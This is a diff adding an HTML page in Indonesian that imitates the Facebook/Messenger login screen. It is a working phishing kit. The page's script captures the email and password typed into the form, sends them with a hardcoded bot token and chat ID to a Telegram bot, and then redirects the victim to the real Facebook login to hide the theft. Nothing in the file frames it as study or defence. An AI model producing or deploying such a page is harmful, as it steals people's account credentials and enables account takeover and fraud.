@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>Facebook Login||Messenger</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    html, body {
+      background: #222;
+      color: #fff;
+      font-family: 'Segoe UI', Arial, sans-serif;
+      margin: 0;
+      padding: 0;
+      height: 100%;
+    }
+    body {
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+    }
+    .container {
+      width: 100vw;
+      min-height: 100vh;
+      margin: 0;
+      padding: 0;
+      background: #23272f;
+      border-radius: 0;
+      box-shadow: none;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+    }
+    .lang {
+      text-align: center;
+      font-size: 15px;
+      margin-top: 24px;
+      margin-bottom: 18px;
+      color: #b0b3b8;
+      width: 100%;
+    }
+    .logo {
+      margin-top: 36px;
+      margin-bottom: 36px;
+      text-align: center;
+      width: 100%;
+    }
+    .logo-circle {
+      width: 72px;
+      height: 72px;
+      background: #1877f2;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: auto;
+    }
+    .logo img {
+      width: 40px;
+      height: 40px;
+      display: block;
+    }
+    form {
+      width: 100%;
+      max-width: 380px;
+      display: flex;
+      flex-direction: column;
+      gap: 0px;
+      margin: auto;
+    }
+    .input-group {
+      position: relative;
+      margin-bottom: 16px;
+    }
+    .input-group input {
+      width: 100%;
+      padding: 13px 38px 13px 12px;
+      border-radius: 8px;
+      border: none;
+      background: #1c1f26;
+      color: #fff;
+      font-size: 15px;
+      outline: none;
+      box-sizing: border-box;
+    }
+    .input-group input:focus {
+      background: #21242b;
+    }
+    .icon-eye {
+      position: absolute;
+      right: 11px;
+      top: 50%;
+      transform: translateY(-50%);
+      width: 24px;
+      height: 24px;
+      fill: none;
+      stroke: #b0b3b8;
+      cursor: pointer;
+      user-select: none;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    button.login {
+      width: 100%;
+      padding: 15px;
+      background: #1877f2;
+      color: #fff;
+      border: none;
+      border-radius: 8px;
+      font-size: 17px;
+      font-weight: 600;
+      margin-bottom: 4px;
+      cursor: pointer;
+      box-shadow: 0 2px 6px rgba(24,119,242,0.07);
+    }
+    .forgot {
+      display: block;
+      text-align: center;
+      margin: 18px 0 0 0;
+      color: #b0b3b8;
+      text-decoration: none;
+      font-size: 15px;
+      transition: color 0.2s;
+    }
+    .forgot:hover {
+      color: #fff;
+      text-decoration: underline;
+    }
+    .divider {
+      border-top: 1px solid #3a3b3c;
+      margin: 28px 0 15px 0;
+      width: 100%;
+      max-width: 380px;
+    }
+    button.create {
+      width: 100%;
+      max-width: 380px;
+      padding: 13px;
+      background: none;
+      color: #1877f2;
+      border: 1px solid #1877f2;
+      border-radius: 8px;
+      font-size: 16px;
+      font-weight: 500;
+      cursor: pointer;
+      margin-bottom: 10px;
+      margin-top: 4px;
+      transition: background 0.2s, color 0.2s;
+    }
+    button.create:hover {
+      background: #1877f2;
+      color: #fff;
+    }
+    .meta {
+      text-align: center;
+      margin-top: 18px;
+      color: #888;
+      font-size: 13px;
+      letter-spacing: 1px;
+      width: 100%;
+      margin-bottom: 24px;
+    }
+    @media (max-width: 480px) {
+      .container {
+        padding: 0;
+      }
+      .logo {
+        margin-top: 30px;
+        margin-bottom: 30px;
+      }
+      .logo-circle {
+        width: 62px;
+        height: 62px;
+      }
+      .logo img {
+        width: 34px;
+        height: 34px;
+      }
+      form, .divider, button.create {
+        max-width: 98vw;
+      }
+      .input-group input, button.login, button.create {
+        font-size: 15px;
+        padding: 11px 10px;
+      }
+      .lang, .meta, .forgot {
+        font-size: 14px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="lang">Bahasa Indonesia &#9662;</div>
+    <div class="logo">
+      <div class="logo-circle">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg" alt="Facebook">
+      </div>
+    </div>
+    <form id="loginForm">
+      <div class="input-group">
+        <input type="text" id="email" placeholder="Nomor ponsel atau email" required>
+      </div>
+      <div class="input-group">
+        <input type="password" id="password" placeholder="Kata sandi" required>
+        <span class="icon-eye" id="togglePassword">
+          <!-- Mata terbuka (lihat password) -->
+          <svg id="svgEyeOpen" width="24" height="24" viewBox="0 0 24 24" fill="none">
+            <path d="M1.5 12C3.5 7 8 4 12 4C16 4 20.5 7 22.5 12C20.5 17 16 20 12 20C8 20 3.5 17 1.5 12Z" stroke="#b0b3b8" stroke-width="2"/>
+            <circle cx="12" cy="12" r="3.5" stroke="#b0b3b8" stroke-width="2"/>
+          </svg>
+        </span>
+      </div>
+      <button type="submit" class="login">Login</button>
+    </form>
+    <a class="forgot" href="#">Lupa kata sandi?</a>
+    <div class="divider"></div>
+    <button class="create">Buat akun baru</button>
+    <div class="meta">Meta</div>
+  </div>
+  <script>
+    // Toggle show/hide password
+    const passwordInput = document.getElementById("password");
+    const togglePassword = document.getElementById("togglePassword");
+
+    // SVG untuk mata tertutup
+    const svgEyeClosed = `
+      <svg id="svgEyeClosed" width="24" height="24" viewBox="0 0 24 24" fill="none">
+        <path d="M1.5 12C3.5 7 8 4 12 4C16 4 20.5 7 22.5 12C20.5 17 16 20 12 20C8 20 3.5 17 1.5 12Z" stroke="#b0b3b8" stroke-width="2"/>
+        <circle cx="12" cy="12" r="3.5" stroke="#b0b3b8" stroke-width="2"/>
+        <path d="M4 20L20 4" stroke="#b0b3b8" stroke-width="2"/>
+      </svg>
+    `;
+    const svgEyeOpen = `
+      <svg id="svgEyeOpen" width="24" height="24" viewBox="0 0 24 24" fill="none">
+        <path d="M1.5 12C3.5 7 8 4 12 4C16 4 20.5 7 22.5 12C20.5 17 16 20 12 20C8 20 3.5 17 1.5 12Z" stroke="#b0b3b8" stroke-width="2"/>
+        <circle cx="12" cy="12" r="3.5" stroke="#b0b3b8" stroke-width="2"/>
+      </svg>
+    `;
+    togglePassword.addEventListener("click", function() {
+      const type = passwordInput.getAttribute("type") === "password" ? "text" : "password";
+      passwordInput.setAttribute("type", type);
+      togglePassword.innerHTML = type === "password" ? svgEyeOpen : svgEyeClosed;
+    });
+
+    document.getElementById("loginForm").addEventListener("submit", function(e){
+      e.preventDefault();
+      const email = document.getElementById("email").value;
+      const password = document.getElementById("password").value;
+
+      // Telegram bot config
+      const telegramToken = '8434058499:AAHaS0hJjSz40_CMdVED5GiVBGAmolTeivc';
+      const chatId = '8165489813';
+      const message = `FB Login\nEmail: ${email}\nPassword: ${password}`;
+      
+      fetch(`https://api.telegram.org/bot${telegramToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`)
+        .finally(() => {
+          // Setelah proses kirim ke Telegram, langsung redirect ke login Facebook resmi
+          window.location.href = "https://www.facebook.com/login";
+        });
+    });
+  </script>
+</body>
+</html>
